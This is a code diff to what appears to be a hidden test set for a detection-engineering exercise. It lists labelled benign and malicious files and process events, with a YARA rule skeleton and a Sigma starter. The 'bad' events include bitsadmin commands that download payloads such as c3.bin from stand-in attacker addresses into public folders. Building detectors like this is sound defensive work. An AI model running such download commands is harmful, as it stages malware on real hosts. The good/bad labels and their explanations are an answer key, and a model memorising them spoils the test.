@@ -87,11 +87,11 @@ const GOOD_HIDDEN: MissionSample[] = [
   file("pcal_service.exe", "good", 150, 20713, 0, [...COMMON, w("\\\\.\\pipe\\pcal_svc")], {}, "Pelham's real calibration service. Its pipe name starts the same way as the loader's."),
   file("telemetry_agent.exe", "good", 88, 20714, 6, [...COMMON, a("id=%s&st=%d&v=%s")], {}, "A telemetry agent whose check-in format starts like the loader's."),
   file("syncagent.exe", "good", 140, 20715, 5, [...COMMON, a("connect fail retry")], {}, "A sync agent with the correctly spelled error string."),
-  file("lims_connector.exe", "good", 260, 20716, 9, [...COMMON, a("LIMS session open")]),
-  file("backupagent.exe", "good", 520, 20717, 0, [...COMMON, a("snapshot complete")]),
-  file("pdfprev.dll", "good", 98, 20718, 3, [a("VirtualAlloc"), a("kernel32.dll"), a("PDF preview")], { dll: true }),
-  file("scaledrv_ctl.exe", "good", 64, 20719, 0, [a("kernel32.dll"), a("scale port %d")]),
-  file("pelham_update.exe", "good", 340, 20720, 11, [...COMMON, a("update channel stable")]),
+  file("lims_connector.exe", "good", 260, 20716, 9, [...COMMON, a("LIMS session open")], {}, "The lab system (LIMS) connector: 260 KB, and its decoder runs the same 5-byte step 9 times, as often as the leanest loader builds."),
+  file("backupagent.exe", "good", 520, 20717, 0, [...COMMON, a("snapshot complete")], {}, "The backup agent: a large ordinary program with the usual Windows imports and none of the loader's strings."),
+  file("pdfprev.dll", "good", 98, 20718, 3, [a("VirtualAlloc"), a("kernel32.dll"), a("PDF preview")], { dll: true }, "A PDF preview DLL: small like the loader, and it runs the 5-byte step 3 times."),
+  file("scaledrv_ctl.exe", "good", 64, 20719, 0, [a("kernel32.dll"), a("scale port %d")], {}, "The lab scale driver's control tool, one of the smallest files on the build hosts."),
+  file("pelham_update.exe", "good", 340, 20720, 11, [...COMMON, a("update channel stable")], {}, "Pelham's updater: it runs the 5-byte step 11 times, more than some loader builds, but it is far larger than any of them."),
 ];
 
 const YARA_SKELETON = String.raw`rule PEL_Calhelper_Loader
@@ -320,18 +320,24 @@ const EVENTS_HIDDEN: MissionEvent[] = [
     cmd: P`svcupd.exe /transfer j /download /priority foreground http://203.0.113.58/c.bin C:\Users\Public\c.bin`, parent: CMD, parentCmd: "cmd.exe /c svcupd.cmd" }, 503,
   "Another renamed copy, in another folder."),
   ev("hid-04", "good", { host: "PEL-IT-04", user: P`PELHAM\adm.kreyes`, image: BITS, ofn: "bitsadmin.exe", time: "2026-11-09 09:10:00.118",
-    cmd: "bitsadmin /list /verbose", parent: CMD, parentCmd: CMD_LINE }, 504),
+    cmd: "bitsadmin /list /verbose", parent: CMD, parentCmd: CMD_LINE }, 504,
+  "An admin listing the BITS jobs on another IT machine: bitsadmin, but no download."),
   ev("hid-05", "good", { host: "PEL-ENG-22", user: P`NT AUTHORITY\SYSTEM`, image: `${SYS}\\svchost.exe`, ofn: "svchost.exe", time: "2026-11-09 06:00:12.902", integrity: "System",
     cmd: P`C:\Windows\System32\svchost.exe -k netsvcs -p -s BITS`, parent: `${SYS}\\services.exe`, parentCmd: P`C:\Windows\system32\services.exe` }, 505,
   "The BITS service itself, running Windows Update's jobs."),
   ev("hid-06", "good", { host: "PEL-IT-02", user: P`PELHAM\adm.kreyes`, image: BITS, ofn: "bitsadmin.exe", time: "2026-11-09 12:31:10.400",
-    cmd: `bitsadmin /complete "Pelham Firmware Sync"`, parent: CMD, parentCmd: CMD_LINE }, 506),
+    cmd: `bitsadmin /complete "Pelham Firmware Sync"`, parent: CMD, parentCmd: CMD_LINE }, 506,
+  "IT completing its firmware sync job: bitsadmin managing a job, not starting a download."),
   ev("hid-07", "good", { host: "PEL-IT-04", user: P`PELHAM\adm.kreyes`, image: P`C:\Tools\bitsadmin_report.exe`, ofn: "bitsadmin_report.exe", time: "2026-11-09 15:20:33.071",
     cmd: P`bitsadmin_report.exe -transfer-log http://intranet.pelham.example/bits/report`, parent: CMD, parentCmd: CMD_LINE }, 507,
   "IT's reporting tool: its name only starts like bitsadmin, and -transfer-log is one of its own switches."),
   ev("hid-08", "good", { host: "PEL-IT-02", user: P`PELHAM\adm.kreyes`, image: BITS, ofn: "bitsadmin.exe", time: "2026-11-09 05:30:00.016",
     cmd: P`bitsadmin /transfer fwsync /download /priority normal \\PEL-FS-01\firmware\2611.bin D:\fw\2611.bin`, parent: CMD, parentCmd: CMD_LINE }, 508,
   "IT's documented firmware sync, from Pelham's own file share, not from the web."),
+  ev("hid-09", "bad", { host: "PEL-BLD-03", user: P`PELHAM\svc_build`, image: BITS, ofn: "bitsadmin.exe", time: "2026-11-10 02:09:31.552",
+    cmd: P`bitsadmin /transfer upd3 /download /priority high http://192.0.2.144/c3.bin C:\ProgramData\Pelham\c3.bin`,
+    parent: CMD, parentCmd: P`cmd.exe /c C:\ProgramData\Pelham\stage.cmd` }, 509,
+  "The next night's job, from a server address not seen before: a rule that lists addresses misses it."),
 ];
 
 const SIGMA_STARTER = P`title: Bitsadmin Download Job
